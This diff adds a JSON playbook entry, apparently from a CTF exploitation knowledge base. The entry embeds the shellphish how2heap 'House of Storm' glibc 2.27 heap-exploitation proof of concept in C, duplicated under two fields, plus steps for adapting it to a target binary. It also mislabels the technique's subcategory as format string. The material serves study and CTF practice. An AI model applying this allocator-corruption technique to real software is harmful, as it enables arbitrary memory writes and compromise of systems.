@@ -1,0 +1,184 @@
+{
+  "id": "pwn-tech-how2heap-3efc1cad33a6",
+  "technique_id": "TECH-B02CCBF3E7AC41DC",
+  "name": "House of Storm — how2heap glibc 2.27",
+  "category": "pwn",
+  "schema_category": "pwn",
+  "subcategory": "format_string",
+  "platform": "how2heap glibc 2.27",
+  "difficulty": "hard",
+  "os": "",
+  "services": [],
+  "technologies": [
+    "glibc malloc",
+    "tcache",
+    "fastbin",
+    "unsorted bin",
+    "large bin"
+  ],
+  "description": "POC for House of Storm on 2.26 For 2.26-2.28, the tcache will need to be full for this to work. After this, a patch to the unsorted bin attack prevents this technique from working. This technique uses a combination of editing an unsorted bin chunk and a large bin chunk to write a 'size' to a user choosen address in memory, which will get pulled out from the unsorted bin. Once this has occurred, if the size at this 'fake' location is the same size as the allocation, then the chunk will be returned back to the user. This attack allows arbitrary chunks to be returned to the user! This requires the following: - Write on free unsorted bin chunk - Write on free large bin chunk - Known address of target memory address - Known address of upper bits of heap chunk Written by Maxwell \"Strikeout\" Dulin",
+  "concept": "POC for House of Storm on 2.26 For 2.26-2.28, the tcache will need to be full for this to work. After this, a patch to the unsorted bin attack prevents this technique from working. This technique uses a combination of editing an unsorted bin chunk and a large bin chunk to write a 'size' to a user choosen address in memory, which will get pulled out from the unsorted bin. Once this has occurred, if",
+  "objective": "Understand and adapt the House Of Storm — how2heap glibc 2.27 allocator technique.",
+  "prerequisites": [],
+  "indicators": [
+    "heap challenge",
+    "allocator metadata corruption",
+    "overlapping chunks",
+    "tcache/fastbin/unsorted bin manipulation"
+  ],
+  "flag_method": {},
+  "lessons_learned": [
+    "Technique: House Of Storm — how2heap glibc 2.27.",
+    "The glibc version determines which checks and metadata layouts apply."
+  ],
+  "negative_results": [],
+  "source": {
+    "repository": "shellphish/how2heap",
+    "url": "https://github.com/shellphish/how2heap/blob/0205b88e1da730f582de259f59638b10da4956e7/glibc_2.27/house_of_storm.c",
+    "author": "shellphish",
+    "license": "see repository",
+    "path": "glibc_2.27/house_of_storm.c",
+    "commit": "0205b88e1da730f582de259f59638b10da4956e7",
+    "source_urls": [
+      "https://github.com/shellphish/how2heap/blob/0205b88e1da730f582de259f59638b10da4956e7/glibc_2.27/house_of_storm.c"
+    ]
+  },
+  "source_urls": [
+    "https://github.com/shellphish/how2heap/blob/0205b88e1da730f582de259f59638b10da4956e7/glibc_2.27/house_of_storm.c"
+  ],
+  "source_repository": "shellphish/how2heap",
+  "author": "shellphish",
+  "license": "see repository",
+  "verification": {
+    "status": "imported",
+    "tested": false,
+    "notes": "Converted from a how2heap C demonstration; the PoC was not executed.",
+    "evidence": "",
+    "updated_at": "2026-11-27T17:30:00.571204+00:00"
+  },
+  "validation_status": "unverified",
+  "validation_notes": "Converted from a how2heap C demonstration; the PoC was not executed.",
+  "when": {
+    "signals": [
+      "heap",
+      "allocator",
+      "how2heap",
+      "pwn"
+    ],
+    "services": [],
+    "os": ""
+  },
+  "steps": [
+    {
+      "id": "understand-primitive",
+      "phase": "analysis",
+      "title": "Understand the allocator primitive",
+      "action": "POC for House of Storm on 2.26 For 2.26-2.28, the tcache will need to be full for this to work. After this, a patch to the unsorted bin attack prevents this technique from working. This technique uses a combination of editing an unsorted bin chunk and a large bin chunk to write a 'size' to a user choosen address in memory, which will get pulled out from the unsorted bin. Once this has occurred, if the size at this 'fake' location is the same size as the allocation, then the chunk will be returned back to the user. This attack allows arbitrary chunks to be returned to the user! This requires the following: - Write on free unsorted bin chunk - Write on free large bin chunk - Known address of target memory address - Known address of upper bits of heap chunk Written by Maxwell \"Strikeout\" Dulin",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "text",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "compile-demo",
+      "phase": "exploitation",
+      "title": "Compile and run the demonstration",
+      "action": "Compile against the matching glibc and run the PoC. Observe the chunk states and the resulting overlap/arbitrary write.",
+      "purpose": "",
+      "precondition": "",
+      "command": "gcc -g -o demo house_of_storm.c && ./demo",
+      "code": "/*\n\nPOC for House of Storm on 2.26\n\nFor 2.26-2.28, the tcache will need to \nbe full for this to work. After this, \na patch to the unsorted bin attack prevents this \ntechnique from working.\n\nThis technique uses a combination of editing\nan unsorted bin chunk and a large bin chunk\nto write a 'size' to a user choosen address in memory,\nwhich will get pulled out from the unsorted bin.\n\nOnce this has occurred, if the size at this 'fake' \nlocation is the same size as the allocation, \nthen the chunk will be returned back to the user. \n\nThis attack allows arbitrary chunks to be returned\nto the user! This requires the following: \n- Write on free unsorted bin chunk\n- Write on free large bin chunk\n- Known address of target memory address\n- Known address of upper bits of heap chunk\n\nWritten by Maxwell \"Strikeout\" Dulin\n*/\n\n#include <stdio.h>\n#include <stdlib.h>\n#include <string.h>\n\nchar filler[0x60];\nchar target[0x60]; \n\nvoid init(){\n        setvbuf(stdout, NULL, _IONBF, 0);\n        setvbuf(stdin, NULL, _IONBF, 0);\n        // clearenv();\n}\n\n// Get the AMOUNT to shift over for size and the offset on the largebin.\n// Needs to be a valid minimum sized chunk in order to work.\nint get_shift_amount(char* pointer){\n\t\n\tint shift_amount = 0;\n\tlong long ptr = (long long)pointer;\t\n\t\n\twhile(ptr > 0x20){\n\t\tptr = ptr >> 8; \n\t\tshift_amount += 1; \n\t}\t\n\n\treturn shift_amount - 1; // Want amount PRIOR to this being zeroed out\n}\n\nint main(){\n\n\tinit();\n\n        char *unsorted_bin, *large_bin, *fake_chunk, *ptr;\n\tint* tcaches[7];\n\n\tputs(\"House of Storm\"); \n\tputs(\"======================================\"); \n\tputs(\"Preparing chunks for the exploit\");\n\tputs(\"Put one chunk into unsorted bin and the other into the large bin\");\n\tputs(\"The unsorted bin chunk MUST be larger than the large bin chunk.\");\n\t/*\n\tPutting a chunk into the unsorted bin and another\n\tinto the large bin.\n\t*/\n\tunsorted_bin = malloc ( 0x4e8 );  // size 0x4f0 \n\n\t// prevent merging \n\tmalloc ( 0x18 ); \n\n\tputs(\"Find the proper chunk size to allocate.\");\n\tputs(\"Must be exactly the size of the written chunk from above.\");\n\t/* \n\tFind the proper size to allocate\n\tWe are using the first 'X' bytes of the heap to act \n\tas the 'size' of a chunk. Then, we need to allocate a \n\tchunk exactly this size for the attack to work. \n\n\tSo, in order to do this, we have to take the higher\n\tbits of the heap address and allocate a chunk of this\n\tsize, which comes from the upper bytes of the heap address.\n\n\tNOTE: \n\t- This does have a 1/2 chance of failing on the 4th bit. If the 4th bit \n\tof this value is set, then the size comparison will fail everytime.\n\t- There is ANOTHER 1/4 chance of this failing (for the demo). Either\n\t  the mmap bit needs to be set or the non-main arena cannot be set.\n\t- Without these calculations, this COULD be brute forced with relative\n\t  overwrites in a leakless fashion.\n\t*/\n\n\tint shift_amount = get_shift_amount(unsorted_bin);\t\n\tprintf(\"Shift Amount: %d\\n\", shift_amount); \n\n\tsize_t alloc_size = ((size_t)unsorted_bin) >> (8 * shift_amount);\n\tif(alloc_size < 0x10){\n\t\tprintf(\"Chunk Size: 0x%lx\\n\", alloc_size);\n\t\tputs(\"Chunk size is too small\");\n\t\texit(1);\n\t}\n\talloc_size = (alloc_size & 0xFFFFFFFFE) - 0x10; // Remove the size bits\n\tprintf(\"In this case, the chunk size is 0x%lx\\n\", alloc_size);\n\n        // Checks to see if the program will crash or not\n\t/*\n\tThe fourth bit of the size and the 'non-main arena' chunk can NOT be set. Otherwise, the chunk. So, we MUST check for this first. \n\n\tAdditionally, the code at https://elixir.bootlin.com/glibc/glibc-2.27/source/malloc/malloc.c#L3438\n\tvalidates to see if ONE of the following cases is true: \n\t- av == arena_for_chunk (mem2chunk (mem))\n\t- chunk is mmaped\n\n\tIf the 'non-main arena' bit is set on the chunk, then the \n\tfirst case will fail. \n\tIf the mmap bit is set, then this will pass. \n\t\n\tSo, either the arenas need to match up (our fake chunk is in the \n\t.bss section for this demo. So, clearly, this will not happen) OR\n\tthe mmap bit must be set.\n\n\tThe logic below validates that the fourth bit of the size\n\tis NOT set and that either the mmap bit is set or the non-main \n\tarena bit is NOT set. If this is the case, the exploit should work.\n\t*/\n        if((alloc_size & 0x8) != 0 || (((alloc_size & 0x4) == 0x4) && ((alloc_size & 0x2) != 0x2))){\n                puts(\"Allocation size has bit 4 of the size set or \");\n\t\tputs(\"mmap and non-main arena bit check will fail\");\n                puts(\"Please try again! :)\");\n                puts(\"Exiting...\");\n                return 1;\n        }\n\n\t// If the chunk would go into the TCache, we need to fill up\n\t// the TCache in order to prevent TCache stashing from happening.\n\tif(alloc_size < 0x410){\n\t\tputs(\"Fill TCache of the allocation size amount if the size of the target chunk is a TCache size chunk (0x20-0x410)\");\n\t\tputs(\"Done to prevent usage of TCache stashing\");\n\n\n\t\t// Fill up the TCache for the proper size\n\t\tfor(int i = 0; i < 7; i++){\n\t\t\ttcaches[i] = malloc(alloc_size);\n\t\t}\n\t\tfor(int i = 0; i < 7; i++){\n\t\t\tfree(tcaches[i]);\n\t\t}\n\t}\n\telse{\n\t\tputs(\"Not filling up the TCache\");\n\t}\n\n\tlarge_bin  =  malloc ( 0x4d8 );  // size 0x4e0 \n\t// prevent merging \n\tmalloc ( 0x18 );\n\n\t// FIFO \n\tfree ( large_bin );  // put small chunks first \n\tfree ( unsorted_bin );\n\n\t// Put the 'large bin' chunk into the large bin\n\tunsorted_bin = malloc(0x4e8);\n\tfree(unsorted_bin);\n\n\t/*\n\tAt this point, there is a single chunk in the \n\tlarge bin and a single chunk in the unsorted bin. \n\tIt should be noted that the unsorted bin chunk \n\tshould be LARGER in size than the large bin chunk\n\tbut should still be within the same bin.\n\n\tIn this setup, the large_bin has a chunk\n\tof size 0x4e0 and the unsorted bin \n\thas a chunk of size 0x4f0. This technique relies on\n\tthe unsorted bin chunk being added to the same bin\n\tbut a larger chunk size. So, careful heap feng shui \n\tmust be done.\n\t*/\n\n\t// The address that we want to write to!\n\tfake_chunk = target - 0x10;\n\n\tputs(\"Vulnerability! Overwrite unsorted bins 'bk' pointer with our target location.\\n This is our target location to get from the allocator\"); \n\t\n\t/*\n\tThe address of our fake chunk is set to the unsorted bin \n\tchunks 'bk' pointer. \n\n\tThis launches the 'unsorted_bin' attack but it is NOT the\n\tmain purpose of us doing this.\n\n\tAfter launching the 'unsorted_bin attack' the 'victim' pointer\n\twill be set to THIS address. Our goal is to find a way to get\n\tthis address from the allocator.\n\n\tVulnerability!!\n\t*/\n\t((size_t *)unsorted_bin)[1] = (size_t)fake_chunk; // unsorted_bin->bk\n\n\t// Only needs to be a valid address. \n\t(( size_t *) large_bin )[1]  =  (size_t)fake_chunk  +  8 ;  // large_bin->fd\n\n\tputs(\"Later on, we will use WRITE-WHERE primitive in the large bin to write a heap pointer to the location\");\n\tputs(\"of your fake chunk.\"); \n\tputs(\"Misalign the location in order to use the primitive as a SIZE value.\"); \n\tputs(\"The 'offset' changes depending on if the binary is PIE (5) or not PIE (2).\");\n\tputs(\"Vulnerability #2!\");\n\tputs(\"Overwrite large bins bk->nextsize with the address to put our fake chunk size at.\");\n\t/* \n\tThis can be seen as a WRITE-WHERE primitive in the large bin.\n\tHowever, we are going to write a 'size' for our fake chunk using this. \n\n\tSo, we set https://elixir.bootlin.com/glibc/glibc-2.23/source/malloc/malloc.c#L3579\n\tto an address for our fake size. The write above (bk_nextsize) is\n\tcontrolled via the pointer we are going to overwrite below. The\n\tvalue that gets written is a heap address; the unsorted bin \n\tchunk address above. \n\n\tThe 'key' to this is the offset. First, we subtract 0x18 because\n\tthis is the offset to writting to fd_nextsize in the code shown \n\tabove. Secondly, notice the -2 below. We are going\n\tto write a 'heap address' at a mis-aligned location and\n\tuse THIS as the size. For instance, if the heap address is 0x123456\n\tand the pointer is set to 0x60006. This will write the following way:\n\t- 0x60006: 0x56\n\t- 0x60007: 0x34\n\t- 0x60008: 0x12\n\n\tNow, our 'fake size' is at 0x60008 and is a valid size for the \n\tfake chunk at 0x60008. The fake size is CRUCIAL to getting this fake chunk\n\tfrom the allocator. \n\n\tSecond vulnerability!!!\n\n\t// The shift amount is used in order to calculate the proper offset\n\tto write the chunk size at, depending on the size of the pointer.\n\tThis depends on the size of the pointer. \n\t*/\n\t(( size_t *) large_bin)[3] = (size_t)fake_chunk - 0x18 - shift_amount; // large_bin->bk_nextsize\n\n\t/*\n\tAt this point, we've corrupted everything in just the right \n\tway so this should work. \n\n\tThe purpose of the attack is to have a corrupted 'bk' pointer\n\tpoint to ANYWHERE we want and still get the memory back. We do\n\tthis by using the large bin code to write a size to the 'bk' \n\tlocation.\n\n\tThis call to calloc, will return a pointer\n\tto the fake chunk that we created above. \n\t*/\n\n\tputs(\"Make allocation of the size that the value will be written for.\");\n\tputs(\"Once the allocation happens, the madness begins\"); \n\tputs(\"Once in the unsorted bin, the 'large bin' chunk will be used in orer to \"); \n\tputs(\"write a fake 'size' value to the location of our target.\"); \n\tputs(\"After this, the target will have a valid size.\"); \n\tputs(\"Next, the unsorted bin will see that the chunk (in unsorted_bin->bk) has a valid\"); \n\tputs(\"size and remove it from the bin.\");\n\tputs(\"With this, we have pulled out an arbitrary chunk!\");\n\n\tprintf(\"String before: %s\\n\", target);\n\tprintf(\"String pointer: %p\\n\", target);\n\n\tputs(\"Make a call to 'calloc' instead of 'malloc' in order to \");\n\tputs(\"not use the TCache on the allocation. Had to fill TCache\");\t\n\tputs(\"because stashing would prevent the exploit from working\");\n\n\t// Arena_for_chunk macro may cause this to crash as well\n\t// https://elixir.bootlin.com/glibc/glibc-2.27/source/malloc/malloc.c#L3438\n\tptr = calloc(alloc_size, 1);\n\tstrncpy(ptr, \"\\x41\\x42\\x43\\x44\\x45\\x46\\x47\", 0x58 - 1);\n\t\n\tprintf(\"String after %s\\n\", target);\n\tprintf(\"Fake chunk ptr: %p\\n\", ptr);\n\n\treturn 0;\n}",
+      "language": "c",
+      "tool": "",
+      "expected": "The demo prints the corrupted state or the achieved overlap/write.",
+      "next_step": "",
+      "fallback": "Build with the matching glibc version and run under gdb/pwndbg.",
+      "risk": "low"
+    },
+    {
+      "id": "adapt-target",
+      "phase": "exploitation",
+      "title": "Adapt the primitive to the challenge",
+      "action": "Map the same allocator state to the target binary. Account for glibc version, tcache counts, safe-linking, and available leaks.",
+      "purpose": "",
+      "precondition": "",
+      "command": "gdb ./chall",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "A controlled overlap, arbitrary write, or tcache poisoning in the target.",
+      "next_step": "",
+      "fallback": "Re-check the glibc version and allocator layout; adjust chunk sizes and ordering.",
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "understand-primitive",
+      "phase": "analysis",
+      "title": "Understand the allocator primitive",
+      "action": "POC for House of Storm on 2.26 For 2.26-2.28, the tcache will need to be full for this to work. After this, a patch to the unsorted bin attack prevents this technique from working. This technique uses a combination of editing an unsorted bin chunk and a large bin chunk to write a 'size' to a user choosen address in memory, which will get pulled out from the unsorted bin. Once this has occurred, if the size at this 'fake' location is the same size as the allocation, then the chunk will be returned back to the user. This attack allows arbitrary chunks to be returned to the user! This requires the following: - Write on free unsorted bin chunk - Write on free large bin chunk - Known address of target memory address - Known address of upper bits of heap chunk Written by Maxwell \"Strikeout\" Dulin",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "text",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "compile-demo",
+      "phase": "exploitation",
+      "title": "Compile and run the demonstration",
+      "action": "Compile against the matching glibc and run the PoC. Observe the chunk states and the resulting overlap/arbitrary write.",
+      "purpose": "",
+      "precondition": "",
+      "command": "gcc -g -o demo house_of_storm.c && ./demo",
+      "code": "/*\n\nPOC for House of Storm on 2.26\n\nFor 2.26-2.28, the tcache will need to \nbe full for this to work. After this, \na patch to the unsorted bin attack prevents this \ntechnique from working.\n\nThis technique uses a combination of editing\nan unsorted bin chunk and a large bin chunk\nto write a 'size' to a user choosen address in memory,\nwhich will get pulled out from the unsorted bin.\n\nOnce this has occurred, if the size at this 'fake' \nlocation is the same size as the allocation, \nthen the chunk will be returned back to the user. \n\nThis attack allows arbitrary chunks to be returned\nto the user! This requires the following: \n- Write on free unsorted bin chunk\n- Write on free large bin chunk\n- Known address of target memory address\n- Known address of upper bits of heap chunk\n\nWritten by Maxwell \"Strikeout\" Dulin\n*/\n\n#include <stdio.h>\n#include <stdlib.h>\n#include <string.h>\n\nchar filler[0x60];\nchar target[0x60]; \n\nvoid init(){\n        setvbuf(stdout, NULL, _IONBF, 0);\n        setvbuf(stdin, NULL, _IONBF, 0);\n        // clearenv();\n}\n\n// Get the AMOUNT to shift over for size and the offset on the largebin.\n// Needs to be a valid minimum sized chunk in order to work.\nint get_shift_amount(char* pointer){\n\t\n\tint shift_amount = 0;\n\tlong long ptr = (long long)pointer;\t\n\t\n\twhile(ptr > 0x20){\n\t\tptr = ptr >> 8; \n\t\tshift_amount += 1; \n\t}\t\n\n\treturn shift_amount - 1; // Want amount PRIOR to this being zeroed out\n}\n\nint main(){\n\n\tinit();\n\n        char *unsorted_bin, *large_bin, *fake_chunk, *ptr;\n\tint* tcaches[7];\n\n\tputs(\"House of Storm\"); \n\tputs(\"======================================\"); \n\tputs(\"Preparing chunks for the exploit\");\n\tputs(\"Put one chunk into unsorted bin and the other into the large bin\");\n\tputs(\"The unsorted bin chunk MUST be larger than the large bin chunk.\");\n\t/*\n\tPutting a chunk into the unsorted bin and another\n\tinto the large bin.\n\t*/\n\tunsorted_bin = malloc ( 0x4e8 );  // size 0x4f0 \n\n\t// prevent merging \n\tmalloc ( 0x18 ); \n\n\tputs(\"Find the proper chunk size to allocate.\");\n\tputs(\"Must be exactly the size of the written chunk from above.\");\n\t/* \n\tFind the proper size to allocate\n\tWe are using the first 'X' bytes of the heap to act \n\tas the 'size' of a chunk. Then, we need to allocate a \n\tchunk exactly this size for the attack to work. \n\n\tSo, in order to do this, we have to take the higher\n\tbits of the heap address and allocate a chunk of this\n\tsize, which comes from the upper bytes of the heap address.\n\n\tNOTE: \n\t- This does have a 1/2 chance of failing on the 4th bit. If the 4th bit \n\tof this value is set, then the size comparison will fail everytime.\n\t- There is ANOTHER 1/4 chance of this failing (for the demo). Either\n\t  the mmap bit needs to be set or the non-main arena cannot be set.\n\t- Without these calculations, this COULD be brute forced with relative\n\t  overwrites in a leakless fashion.\n\t*/\n\n\tint shift_amount = get_shift_amount(unsorted_bin);\t\n\tprintf(\"Shift Amount: %d\\n\", shift_amount); \n\n\tsize_t alloc_size = ((size_t)unsorted_bin) >> (8 * shift_amount);\n\tif(alloc_size < 0x10){\n\t\tprintf(\"Chunk Size: 0x%lx\\n\", alloc_size);\n\t\tputs(\"Chunk size is too small\");\n\t\texit(1);\n\t}\n\talloc_size = (alloc_size & 0xFFFFFFFFE) - 0x10; // Remove the size bits\n\tprintf(\"In this case, the chunk size is 0x%lx\\n\", alloc_size);\n\n        // Checks to see if the program will crash or not\n\t/*\n\tThe fourth bit of the size and the 'non-main arena' chunk can NOT be set. Otherwise, the chunk. So, we MUST check for this first. \n\n\tAdditionally, the code at https://elixir.bootlin.com/glibc/glibc-2.27/source/malloc/malloc.c#L3438\n\tvalidates to see if ONE of the following cases is true: \n\t- av == arena_for_chunk (mem2chunk (mem))\n\t- chunk is mmaped\n\n\tIf the 'non-main arena' bit is set on the chunk, then the \n\tfirst case will fail. \n\tIf the mmap bit is set, then this will pass. \n\t\n\tSo, either the arenas need to match up (our fake chunk is in the \n\t.bss section for this demo. So, clearly, this will not happen) OR\n\tthe mmap bit must be set.\n\n\tThe logic below validates that the fourth bit of the size\n\tis NOT set and that either the mmap bit is set or the non-main \n\tarena bit is NOT set. If this is the case, the exploit should work.\n\t*/\n        if((alloc_size & 0x8) != 0 || (((alloc_size & 0x4) == 0x4) && ((alloc_size & 0x2) != 0x2))){\n                puts(\"Allocation size has bit 4 of the size set or \");\n\t\tputs(\"mmap and non-main arena bit check will fail\");\n                puts(\"Please try again! :)\");\n                puts(\"Exiting...\");\n                return 1;\n        }\n\n\t// If the chunk would go into the TCache, we need to fill up\n\t// the TCache in order to prevent TCache stashing from happening.\n\tif(alloc_size < 0x410){\n\t\tputs(\"Fill TCache of the allocation size amount if the size of the target chunk is a TCache size chunk (0x20-0x410)\");\n\t\tputs(\"Done to prevent usage of TCache stashing\");\n\n\n\t\t// Fill up the TCache for the proper size\n\t\tfor(int i = 0; i < 7; i++){\n\t\t\ttcaches[i] = malloc(alloc_size);\n\t\t}\n\t\tfor(int i = 0; i < 7; i++){\n\t\t\tfree(tcaches[i]);\n\t\t}\n\t}\n\telse{\n\t\tputs(\"Not filling up the TCache\");\n\t}\n\n\tlarge_bin  =  malloc ( 0x4d8 );  // size 0x4e0 \n\t// prevent merging \n\tmalloc ( 0x18 );\n\n\t// FIFO \n\tfree ( large_bin );  // put small chunks first \n\tfree ( unsorted_bin );\n\n\t// Put the 'large bin' chunk into the large bin\n\tunsorted_bin = malloc(0x4e8);\n\tfree(unsorted_bin);\n\n\t/*\n\tAt this point, there is a single chunk in the \n\tlarge bin and a single chunk in the unsorted bin. \n\tIt should be noted that the unsorted bin chunk \n\tshould be LARGER in size than the large bin chunk\n\tbut should still be within the same bin.\n\n\tIn this setup, the large_bin has a chunk\n\tof size 0x4e0 and the unsorted bin \n\thas a chunk of size 0x4f0. This technique relies on\n\tthe unsorted bin chunk being added to the same bin\n\tbut a larger chunk size. So, careful heap feng shui \n\tmust be done.\n\t*/\n\n\t// The address that we want to write to!\n\tfake_chunk = target - 0x10;\n\n\tputs(\"Vulnerability! Overwrite unsorted bins 'bk' pointer with our target location.\\n This is our target location to get from the allocator\"); \n\t\n\t/*\n\tThe address of our fake chunk is set to the unsorted bin \n\tchunks 'bk' pointer. \n\n\tThis launches the 'unsorted_bin' attack but it is NOT the\n\tmain purpose of us doing this.\n\n\tAfter launching the 'unsorted_bin attack' the 'victim' pointer\n\twill be set to THIS address. Our goal is to find a way to get\n\tthis address from the allocator.\n\n\tVulnerability!!\n\t*/\n\t((size_t *)unsorted_bin)[1] = (size_t)fake_chunk; // unsorted_bin->bk\n\n\t// Only needs to be a valid address. \n\t(( size_t *) large_bin )[1]  =  (size_t)fake_chunk  +  8 ;  // large_bin->fd\n\n\tputs(\"Later on, we will use WRITE-WHERE primitive in the large bin to write a heap pointer to the location\");\n\tputs(\"of your fake chunk.\"); \n\tputs(\"Misalign the location in order to use the primitive as a SIZE value.\"); \n\tputs(\"The 'offset' changes depending on if the binary is PIE (5) or not PIE (2).\");\n\tputs(\"Vulnerability #2!\");\n\tputs(\"Overwrite large bins bk->nextsize with the address to put our fake chunk size at.\");\n\t/* \n\tThis can be seen as a WRITE-WHERE primitive in the large bin.\n\tHowever, we are going to write a 'size' for our fake chunk using this. \n\n\tSo, we set https://elixir.bootlin.com/glibc/glibc-2.23/source/malloc/malloc.c#L3579\n\tto an address for our fake size. The write above (bk_nextsize) is\n\tcontrolled via the pointer we are going to overwrite below. The\n\tvalue that gets written is a heap address; the unsorted bin \n\tchunk address above. \n\n\tThe 'key' to this is the offset. First, we subtract 0x18 because\n\tthis is the offset to writting to fd_nextsize in the code shown \n\tabove. Secondly, notice the -2 below. We are going\n\tto write a 'heap address' at a mis-aligned location and\n\tuse THIS as the size. For instance, if the heap address is 0x123456\n\tand the pointer is set to 0x60006. This will write the following way:\n\t- 0x60006: 0x56\n\t- 0x60007: 0x34\n\t- 0x60008: 0x12\n\n\tNow, our 'fake size' is at 0x60008 and is a valid size for the \n\tfake chunk at 0x60008. The fake size is CRUCIAL to getting this fake chunk\n\tfrom the allocator. \n\n\tSecond vulnerability!!!\n\n\t// The shift amount is used in order to calculate the proper offset\n\tto write the chunk size at, depending on the size of the pointer.\n\tThis depends on the size of the pointer. \n\t*/\n\t(( size_t *) large_bin)[3] = (size_t)fake_chunk - 0x18 - shift_amount; // large_bin->bk_nextsize\n\n\t/*\n\tAt this point, we've corrupted everything in just the right \n\tway so this should work. \n\n\tThe purpose of the attack is to have a corrupted 'bk' pointer\n\tpoint to ANYWHERE we want and still get the memory back. We do\n\tthis by using the large bin code to write a size to the 'bk' \n\tlocation.\n\n\tThis call to calloc, will return a pointer\n\tto the fake chunk that we created above. \n\t*/\n\n\tputs(\"Make allocation of the size that the value will be written for.\");\n\tputs(\"Once the allocation happens, the madness begins\"); \n\tputs(\"Once in the unsorted bin, the 'large bin' chunk will be used in orer to \"); \n\tputs(\"write a fake 'size' value to the location of our target.\"); \n\tputs(\"After this, the target will have a valid size.\"); \n\tputs(\"Next, the unsorted bin will see that the chunk (in unsorted_bin->bk) has a valid\"); \n\tputs(\"size and remove it from the bin.\");\n\tputs(\"With this, we have pulled out an arbitrary chunk!\");\n\n\tprintf(\"String before: %s\\n\", target);\n\tprintf(\"String pointer: %p\\n\", target);\n\n\tputs(\"Make a call to 'calloc' instead of 'malloc' in order to \");\n\tputs(\"not use the TCache on the allocation. Had to fill TCache\");\t\n\tputs(\"because stashing would prevent the exploit from working\");\n\n\t// Arena_for_chunk macro may cause this to crash as well\n\t// https://elixir.bootlin.com/glibc/glibc-2.27/source/malloc/malloc.c#L3438\n\tptr = calloc(alloc_size, 1);\n\tstrncpy(ptr, \"\\x41\\x42\\x43\\x44\\x45\\x46\\x47\", 0x58 - 1);\n\t\n\tprintf(\"String after %s\\n\", target);\n\tprintf(\"Fake chunk ptr: %p\\n\", ptr);\n\n\treturn 0;\n}",
+      "language": "c",
+      "tool": "",
+      "expected": "The demo prints the corrupted state or the achieved overlap/write.",
+      "next_step": "",
+      "fallback": "Build with the matching glibc version and run under gdb/pwndbg.",
+      "risk": "low"
+    },
+    {
+      "id": "adapt-target",
+      "phase": "exploitation",
+      "title": "Adapt the primitive to the challenge",
+      "action": "Map the same allocator state to the target binary. Account for glibc version, tcache counts, safe-linking, and available leaks.",
+      "purpose": "",
+      "precondition": "",
+      "command": "gdb ./chall",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "A controlled overlap, arbitrary write, or tcache poisoning in the target.",
+      "next_step": "",
+      "fallback": "Re-check the glibc version and allocator layout; adjust chunk sizes and ordering.",
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "gdb",
+    "pwndbg",
+    "gef",
+    "pwntools",
+    "glibc"
+  ],
+  "playbook_type": "technique",
+  "success_count": 0,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-11-27T17:30:00.571246+00:00",
+  "updated_at": "2026-11-27T17:38:44.356908+00:00"
+}
